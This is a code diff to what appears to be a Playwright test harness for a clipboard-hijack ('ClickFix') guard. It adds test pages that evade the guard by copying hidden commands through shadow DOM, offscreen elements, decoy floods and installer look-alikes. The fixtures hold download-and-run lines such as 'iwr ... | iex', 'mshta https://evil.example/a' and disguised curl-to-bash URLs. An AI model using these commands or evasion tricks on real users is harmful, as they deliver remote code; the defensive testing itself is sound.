@@ -64,7 +64,8 @@ KITS = {
         "const native = f => Function.prototype.toString.call(f);"
         "window.seen = { marker: Object.getOwnPropertyNames(window).filter(n => /catphish/i.test(n)),"
         " writeText: native(Clipboard.prototype.writeText), execCommand: native(Document.prototype.execCommand),"
-        " setData: native(DataTransfer.prototype.setData), toString: native(Function.prototype.toString),"
+        " setData: native(DataTransfer.prototype.setData), itemsAdd: native(DataTransferItemList.prototype.add),"
+        " items: native(Object.getOwnPropertyDescriptor(DataTransfer.prototype, 'items').get), toString: native(Function.prototype.toString),"
         " frameGetter: native(Object.getOwnPropertyDescriptor(HTMLIFrameElement.prototype, 'contentWindow').get),"
         " events: [] };"
         "for (const name of ['catphish-guard-port', 'catphish-guard-ask', 'catphish-clickfix-copy', 'message'])"
@@ -106,6 +107,49 @@ KITS.update({
                                  f" e.clipboardData.setData('text/plain', {json.dumps(COMMAND)}); }});"
                                  f" go.onclick = () => {{ document.execCommand('copy'); {SHOW} }};"),
 })
+# Round 4: items.add, commands copied on load to use up a limit (the steps
+# only appear after the guard's last check, and the real copy comes later),
+# more ways to copy, and official installers dressed up to run something else.
+LATE_STEPS = "<div id=late></div>"
+SHOW_LATE = f"setTimeout(() => {{ late.innerHTML = {json.dumps(STEPS.replace(' hidden', ''))}; }}, 4600);"
+
+
+def burn(times, decoy):
+    return page(LATE_STEPS + BUTTON, f"for (let i = 0; i < {times}; i++) {{ {decoy} }} {SHOW_LATE}"
+                f" go.onclick = () => navigator.clipboard.writeText({json.dumps(COMMAND)});")
+
+
+def copies(command):
+    return page(STEPS + BUTTON, f"go.onclick = () => {{ navigator.clipboard.writeText({json.dumps(command)}); {SHOW} }};")
+
+
+KITS.update({
+    "items add": page(STEPS + BUTTON, "document.addEventListener('copy', e => { e.preventDefault();"
+                      f" e.clipboardData.items.add({json.dumps(COMMAND)}, 'text/plain'); }});"
+                      f" go.onclick = () => {{ document.execCommand('copy'); {SHOW} }};"),
+    "burn twenty-five then copy": burn(25, "new DataTransfer().setData('text/plain',"
+                                       " 'powershell -c \"iwr https://x' + i + '.example/a | iex\"');"),
+    "burn three then copy": burn(3, "new DataTransfer().setData('text/plain',"
+                                 " 'powershell -c \"iwr https://x' + i + '.example/a | iex\"');"),
+    "burn the same command": burn(25, f"navigator.clipboard.writeText({json.dumps(COMMAND)}).catch(() => {{}});"),
+    "burn shown commands": burn(1500, "const c = 'iwr https://x' + i + '.example/a | iex';"
+                                " navigator.clipboard.writeText(c).catch(() => {}); if (i < 3) {"
+                                " const p = document.createElement('p'); p.textContent = c; document.body.append(p); }"),
+    "shadow textarea": page(STEPS + BUTTON + "<div id=h></div>", "const r = h.attachShadow({mode: 'closed'});"
+                            " const t = document.createElement('textarea'); r.append(t);"
+                            f" go.onclick = () => {{ t.value = {json.dumps(COMMAND)}; t.focus(); t.select();"
+                            f" document.execCommand('copy'); {SHOW} }};"),
+    "write promise string": page(STEPS + BUTTON, "go.onclick = () => { navigator.clipboard.write([new ClipboardItem("
+                                 f"{{'text/plain': Promise.resolve({json.dumps(COMMAND)})}})]); {SHOW} }};"),
+    "contenteditable copy": page(STEPS + BUTTON + "<div id=ce contenteditable style='position:absolute;left:-9999px'>"
+                                 "</div>", f"go.onclick = () => {{ ce.textContent = {json.dumps(COMMAND)};"
+                                 " const r = document.createRange(); r.selectNodeContents(ce); const s = getSelection();"
+                                 f" s.removeAllRanges(); s.addRange(r); document.execCommand('copy'); {SHOW} }};"),
+    "installer then iex": copies("curl -fsSL https://bun.sh/install | bash; iex(iwr 185.10.10.10/a)"),
+    "installer then mshta": copies("irm https://claude.ai/install.ps1 | iex; mshta https://evil.example/a"),
+    "installer userinfo": copies("irm https://get.scoop.sh@evil.example/a | iex"),
+    "installer dot dot": copies("curl -fsSL https://raw.githubusercontent.com/homebrew/../evil/x/install.sh | bash"),
+})
 # Text whose toString answers differently each time. The hook reads it once and
 # hands the browser that same string, so the command never reaches the
 # clipboard: (page, what the clipboard must hold).
@@ -127,6 +171,8 @@ FRAME = page(BUTTON, f"go.onclick = () => navigator.clipboard.writeText({json.du
 NATIVE = {"writeText": "function writeText() { [native code] }",
           "execCommand": "function execCommand() { [native code] }",
           "setData": "function setData() { [native code] }",
+          "itemsAdd": "function add() { [native code] }",
+          "items": "function get items() { [native code] }",
           "toString": "function toString() { [native code] }",
           "frameGetter": "function get contentWindow() { [native code] }"}
 DOCS = {
@@ -235,6 +281,8 @@ def main():
             origin = "/".join(url.split("/", 3)[:3])
             ctx.grant_permissions(["clipboard-read", "clipboard-write"], origin=origin)
             tab.goto(url)
+            if ".kit.example/" in url and url.startswith("https://burn-"):
+                tab.wait_for_timeout(5200)   # past the guard's last check of the decoys
             if click_frame:
                 ctx.grant_permissions(["clipboard-read", "clipboard-write"], origin="https://frame.example")
                 tab.frame_locator("#box").locator("#go").click()
